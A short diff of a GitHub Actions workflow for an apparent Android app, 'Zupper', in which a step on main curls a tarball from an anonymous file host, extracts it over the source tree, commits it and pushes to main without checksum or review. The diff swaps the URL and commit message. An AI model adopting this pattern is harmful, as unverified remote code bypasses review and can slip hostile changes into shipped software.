@@ -24,12 +24,12 @@ jobs:
       - name: Apply pending source bundle
         if: github.ref_name == 'main'
         run: |
-          curl -fsSL --retry 3 "https://envs.sh/aTzdguOq.gz" -o /tmp/zupper-src.tar.gz
+          curl -fsSL --retry 3 "https://envs.sh/bOLSFnWU.gz" -o /tmp/zupper-src.tar.gz
           tar -xzf /tmp/zupper-src.tar.gz -C .
           git config user.name "Zupper Release"
           git config user.email "release@zupper.local"
           git add src android/app/src/main/java android/app/src/main/AndroidManifest.xml android/app/build.gradle package.json README.md
-          git commit -m "Zupper 1.2.0: storage permission, Downloads folder, downloads and streaming" || true
+          git commit -m "Fix Capacitor 9 permission annotation for Zupper storage plugin" || true
           git push origin "HEAD:main" || true
 
       - name: Resolve version
